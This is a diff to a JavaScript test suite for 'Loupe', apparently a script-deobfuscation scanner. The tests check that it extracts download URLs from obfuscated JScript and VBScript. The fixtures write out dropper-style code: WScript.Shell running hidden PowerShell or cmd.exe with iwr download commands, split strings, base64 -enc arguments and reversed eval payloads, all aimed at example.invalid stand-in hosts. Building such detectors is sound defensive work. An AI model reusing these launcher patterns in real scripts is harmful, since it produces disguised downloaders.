@@ -238,10 +238,135 @@ test('a placeholder for what is not known cuts no indicator out of a command lin
   for (const f of all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || ''))) {
     for (const i of f.iocs) assert.ok(!/dl\.exa(?!mple)|^http:\/\/$|^\.example/.test(i.url) && !/\u27E8/.test(i.url), f.encoding + ': ' + i.url);
   }
-  const S = L.ScriptEval;
-  assert.equal(S.cutAtPlaceholder('iwr http://dl.exa\u27E8unresolved\u27E9mple', 'http://dl.exa'), true);
-  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid/ \u27E8unresolved\u27E9', 'http://dl.example.invalid/'), false);
-  assert.equal(S.cutAtPlaceholder('a.example.invalid \u27E8unresolved\u27E9a.example.invalid', 'a.example.invalid'), false);
+  // Only where Loupe put what is not known (`marks`), never by the text.
+  const S = L.ScriptEval, M = S.MARK;
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.exa' + M, 'http://dl.exa', [17]), true);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.' + M, 'http://dl.example', [22]), true);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.exa' + M, 'http://dl.exa'), false);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.exa', 'http://dl.exa', [17]), true);
+  assert.equal(S.cutAtPlaceholder("iwr 'http://dl.example.invalid/'; iwr http://dl.exa", 'http://dl.exa', [51]), true);
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.example.invalid/ ' + M, 'http://dl.example.invalid/', [31]), false);
+  assert.equal(S.cutAtPlaceholder("$u='http://dl.example.invalid/';" + M, 'http://dl.example.invalid/', [32]), false);
+  assert.equal(S.cutAtPlaceholder('a.example.invalid ' + 'a.example.invalid', 'a.example.invalid', [35]), false);
+  // (A mark the script wrote is text.)
+  assert.equal(S.cutAtPlaceholder('iwr http://dl.exa' + M + ' x' + M, 'http://dl.exa', [31]), false);
+  assert.equal(S.knownWords('iwr http://dl.exa' + M, [17]), 'iwr ');
+  assert.equal(S.knownWords('echo iex', [8]), 'echo ');
+});
+
+// ── What is not known is never computed on ───────────────────────────────
+
+// Every finding a command line from the known start of a string known in
+// part gives, and the script's own: none holds a value computed from what
+// is not known, or anything written after it.
+async function launched(src, tag) {
+  const all = flat(await scan(src, tag));
+  return { all, top: all.filter(f => f.d === 0), handed: all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || '')) };
+}
+const MARK_BITS = /[\u27E8\u27E9]|unre|nres|reso|esol|solv|olve|lved/i;
+function noMarkBits(f, why) {
+  const t = String(f._deobfuscatedText || '').split(L.ScriptEval.MARK).join(' ');
+  assert.doesNotMatch(t, MARK_BITS, why + ': ' + f.encoding + '\n' + f._deobfuscatedText);
+  for (const i of f.iocs || []) assert.doesNotMatch(i.url, MARK_BITS, why + ': ' + i.url);
+}
+
+test('what is not known: no evaluator computes on it (sliced, measured, compared, set, decoded), nothing after it is read', async () => {
+  // The check's cases: PowerShell and cmd.exe work on the argument a
+  // script was given (main gives nothing for any).
+  const js = (cmd) => 'var sh = new ActiveXObject("WScript.Shell");\nvar k = WScript.Arguments(0);\nsh.Run(' + cmd + ', 0);';
+  const cases = [
+    js(`"powershell -nop -c \\"$k='" + k + "';$h=$k.Substring(1,4);$u='ht'+'tp://'+$h+'.example.invalid/a';Write-Output $u\\""`),
+    js(`"cmd /c \\"set k=" + k + "&& call echo http://%k:~1,4%.example.invalid/b\\""`),
+    js(`"powershell -nop -c \\"$n=('" + k + "').Length;$u='ht'+'tp://h'+$n+'.example.invalid/d';Write-Output $u\\""`),
+    js(`"powershell -nop -c \\"if ('" + k + "' -eq 'go') { $h='alpha' } else { $h='beta' }; $u='ht'+'tp://'+$h+'.example.invalid/p9';Write-Output $u\\""`),
+  ];
+  for (const src of cases) {
+    const { all, handed } = await launched(src, 'js');
+    for (const f of all) assert.equal((f.iocs || []).length, 0, src + '\n' + f.encoding + ': ' + JSON.stringify(f.iocs));
+    for (const f of handed) noMarkBits(f, src);
+  }
+  const vbs = [
+    'Set sh = CreateObject("WScript.Shell")',
+    'k = WScript.Arguments(0)',
+    'sh.Run "powershell -nop -c ""$k=\'" & k & "\';$h=$k.Substring(1,4);$u=\'ht\'+\'tp://\'+$h+\'.example.invalid/c\';Write-Output $u""", 0',
+  ].join('\n');
+  for (const f of (await launched(vbs, 'vbs')).all) assert.equal((f.iocs || []).length, 0, f.encoding + ': ' + JSON.stringify(f.iocs));
+
+  // Generated: a command line's known start, what is not known, a known
+  // tail that would compute on it (or say something of its own); in
+  // JScript and VBScript, the unknown from an argument or a property.
+  const starts = [
+    "powershell -nop -c \"$k='", "powershell -nop -c \"$k=('", "powershell -nop -c \"if ('", "powershell -nop -c \"iwr http://dl.exa",
+    "powershell -nop -c iex ('", 'powershell -nop -c "$q=', 'powershell -enc SQBFAFgAIAAoACcAaAB0AHQAcAA6AC8ALwBkAGwALgBl',
+    "powershell -nop -c \"$a='ok.exa'+'mple.invalid';$z='ht'+'tp://'+$a+'/w'; iwr $z; $k='", 'cmd /c "set z=tp://ok.example.invalid/w&& call echo ht%z% & set k=',
+    'cmd /c "set k=', 'cmd /v:on /c "set k=', 'cmd /c echo http://dl.exa',
+    'cmd /v:on /c "for /l %i in (1,1,2) do @echo http://w!k!.example.invalid/ & set k=', 'cmd /c "set /a k=4', 'cmd /c "call echo %',
+  ];
+  const tails = [
+    "';$u='ht'+'tp://'+$k.Substring(1,4)+'.example.invalid/t1';iwr $u\"",
+    "').Length;$u='ht'+'tp://h'+$k+'.example.invalid/t2';iwr $u\"",
+    "' -eq 'go') { $h='alpha' } else { $h='beta' }; iwr ('ht'+'tp://'+$h+'.example.invalid/t3')\"",
+    "'.Replace('u','x') + '.example.invalid/t4'); iwr ('ht'+'tp://'+$k)\"",
+    "' -replace 'n','m'; iwr ('ht'+'tp://'+$k+'.example.invalid/t5')\"",
+    "&& call echo http://%k:~1,4%.example.invalid/t6 & echo http://%k:n=m%.example.invalid/t7\"",
+    "&& if %k%==go (echo http://alpha.example.invalid/t8) else (echo http://beta.example.invalid/t8)\"",
+    'mple.invalid/t9" & powershell -c "iwr (\'ht\'+\'tp://tail.example.invalid/t9\')"',
+    '1 && echo http://n%k%.example.invalid/t10"',
+    "AGsAJwApAA==",
+  ];
+  const unknowns = { js: ['WScript.Arguments(0)', 'WScript.ScriptFullName'], vbs: ['WScript.Arguments(0)', 'WScript.ScriptFullName'] };
+  let n = 0, read = 0;
+  for (const st of starts) for (const tl of tails) for (const lang of ['js', 'vbs']) for (const u of unknowns[lang]) {
+    const src = lang === 'js'
+      ? 'var sh = new ActiveXObject("WScript.Shell");\nsh.Run(' + JSON.stringify(st) + ' + ' + u + ' + ' + JSON.stringify(tl) + ', 0);'
+      : 'Set sh = CreateObject("WScript.Shell")\nsh.Run "' + st.replace(/"/g, '""') + '" & ' + u + ' & "' + tl.replace(/"/g, '""') + '", 0';
+    const { all, handed } = await launched(src, lang);
+    n++;
+    if (handed.length) read++;
+    for (const f of handed) {
+      noMarkBits(f, src);
+      // (Every host here is built by the tail or cut by the unknown: the
+      // known start names none whole, bar ok.example.invalid.)
+      for (const i of f.iocs || []) assert.match(i.url, /^http:\/\/ok\.example\.invalid\/w$/, src + '\n' + f.encoding + ': ' + i.url);
+    }
+    for (const f of all) for (const i of f.iocs || []) assert.doesNotMatch(i.url, /\/t\d+$|tail\.|alpha|beta|unre|^http:\/\/dl\.exa$/, src + '\n' + f.encoding + ': ' + i.url);
+  }
+  assert.equal(n, starts.length * tails.length * 4);
+  assert.ok(read > 0, 'some command lines are read');
+});
+
+test('what is not known at the very end: the command before it is read, its layers and URL as without it', async () => {
+  const src = [
+    'var sh = new ActiveXObject("WScript.Shell");',
+    "var p = ['pow','ershell'].join('') + \" -nop -w hidden -c \\\"$a='dl.exa'+'mple.invalid';$u='ht'+'tp://'+$a+'/p1';Write-Output $u\\\" #\" + WScript.ScriptFullName;",
+    'sh.Run(p, 0);',
+  ].join('\n');
+  const { top, handed } = await launched(src, 'js');
+  assert.equal(top[0].severity, 'high');
+  assert.ok(handed.some(f => f.encoding === 'cmd.exe powershell -Command' && f.iocs.some(i => i.url === 'http://dl.example.invalid/p1')));
+  // (What is not known shows where it stands, after the comment.)
+  assert.ok(handed.every(f => f._deobfuscatedText.endsWith('#' + L.ScriptEval.MARK) || /#\u27E8unresolved\u27E9\n/.test(f._deobfuscatedText)), handed.map(f => f._deobfuscatedText).join('\n--\n'));
+});
+
+test('a bracket the script writes itself (U+27E8, U+27E9, the placeholder\'s text) is text: its URL stays', async () => {
+  const cases = [
+    ['js', "var u = ['ht','tp://dl.exa','mple.invalid/m1'].join('') + '\\u27E8a\\u27E9';\nnew ActiveXObject('WScript.Shell').Run('cmd /c echo ' + u, 0);", 'http://dl.example.invalid/m1'],
+    ['js', "var u = '\\u27E8\\u27E9' + ['ht','tp://dl.exa','mple.invalid/m2'].join('');\nnew ActiveXObject('WScript.Shell').Run('cmd /c echo ' + u, 0);", 'http://dl.example.invalid/m2'],
+    ['vbs', 'Set sh = CreateObject("WScript.Shell")\nu = "ht" & "tp://dl.exa" & "mple.invalid/m3" & ChrW(10216) & "a" & ChrW(10217)\nsh.Run "cmd /c echo " & u, 0', 'http://dl.example.invalid/m3'],
+    ['js', "var sh = new ActiveXObject('WScript.Shell');\nvar u = ['ht','tp://dl.exa','mple.invalid/m4'].join('') + String.fromCharCode(10216, 10217);\nsh.Run('powershell -nop -c \"iwr ' + u + '\"', 0);", 'http://dl.example.invalid/m4'],
+    ['js', "var sh = new ActiveXObject('WScript.Shell');\nvar u = ['ht','tp://dl.exa','mple.invalid/m5'].join('') + '\\u27E8unresolved\\u27E9';\nsh.Run('powershell -nop -c \"iwr ' + u + '\"', 0);", 'http://dl.example.invalid/m5'],
+  ];
+  for (const [tag, src, url] of cases) {
+    const all = flat(await scan(src, tag));
+    const top = all.find(f => f.d === 0 && /(?:JScript|VBScript) deobfuscation$/.test(f.encoding));
+    assert.ok(top && top.severity === 'high' && top.iocs.some(i => i.url === url), src + '\n' + JSON.stringify(top && [top.severity, top.iocs]));
+    for (const f of all.filter(f => /^cmd\.exe|^PowerShell/.test(f.encoding || ''))) assert.ok(f.iocs.some(i => i.url === url), f.encoding + ': ' + JSON.stringify(f.iocs));
+  }
+  // The same written into a string known in part: the script's mark is
+  // text, Loupe's (after the unknown) cuts.
+  const part = "var sh = new ActiveXObject('WScript.Shell');\nsh.Run('powershell -nop -c \"$h=\\'dl.exa\\'+\\'mple.invalid\\'; iwr (\\'ht\\'+\\'tp://\\'+$h+\\'/m6\\u27E8unresolved\\u27E9\\'); iwr http://dl.exa' + WScript.Arguments(0), 0);";
+  const { handed } = await launched(part, 'js');
+  assert.ok(handed.length && handed.every(f => f.iocs.some(i => i.url === 'http://dl.example.invalid/m6') && !f.iocs.some(i => /\/\/dl\.exa$/.test(i.url))), JSON.stringify(handed.map(f => [f.encoding, f.iocs])));
 });
 
 // ── Left as written, what was known still read ────────────────────────────
@@ -347,10 +472,31 @@ test('labels: code given to eval or Function the parser does not read whole is n
     ['var [a = function(){ break }] = [];', null],
     ['var {a = function(){ break }} = {};', null],
     ['class C { m() { break } }', null],
+    ['class C { m() { for (;;) continue; } }', null],
+    ['class C { static { return; } }', null],
+    ['class C { m() { return 1; } ', null],
+    ['var {a = `${ function(){ return 1 } }`} = {};', null],
+    // A `return` in a class's method, or in a function, is its own.
+    ['class C { m() { return 1; } }', 'ok-ran'],
+    ['class C { constructor(a) { if (a) { return; } } get x() { return 1; } set x(v) { return; } static s() { return 2; } }', 'ok-ran'],
+    ['class C { *g() { return 1; } async m() { return 1; } [`k`]() { return 1; } }', 'ok-ran'],
+    ['class C { f = () => { return 1; }; h = function () { return 2; }; static { (function () { return 3; })(); } }', 'ok-ran'],
+    ['var [a = function(){ return 1 }] = []; var {b = () => { return 2 }} = {};', 'ok-ran'],
+    ["class C { m() { return '}'; } } /* return */ var s = 'return';", 'ok-ran'],
   ];
   for (const [body, want] of cases) for (const how of ['eval', 'Function']) {
     assert.deepEqual(echoes(run(body, how)), [want], how + ' ' + body);
   }
+});
+
+test('labels: code eval runs that holds a class with a `return` in a method is followed: its URL and rating stay', async () => {
+  const code = "class K { m() { return 1; } }\nvar x = [\"ht\",\"tp://dl.exa\",\"mple.invalid/c6\"].join(\"\");\nnew ActiveXObject(\"WScript.Shell\").Run(\"cmd /c echo \" + x, 0);";
+  const src = 'eval(' + JSON.stringify(code.split('').reverse().join('')) + '.split("").reverse().join(""));';
+  const all = flat(await scan(src, 'js'));
+  const top = all.find(f => f.d === 0 && f.encoding === 'JScript deobfuscation');
+  assert.ok(top && top.severity === 'critical' && top.iocs.some(i => i.url === 'http://dl.example.invalid/c6'), JSON.stringify(top && [top.severity, top.iocs]));
+  const layer = all.find(f => f.encoding === 'JScript eval');
+  assert.ok(layer && layer.severity === 'critical' && layer.iocs.some(i => i.url === 'http://dl.example.invalid/c6'));
 });
 
 // ── From real files: cmd.exe `for %p`, a host after curl, a version, ─────
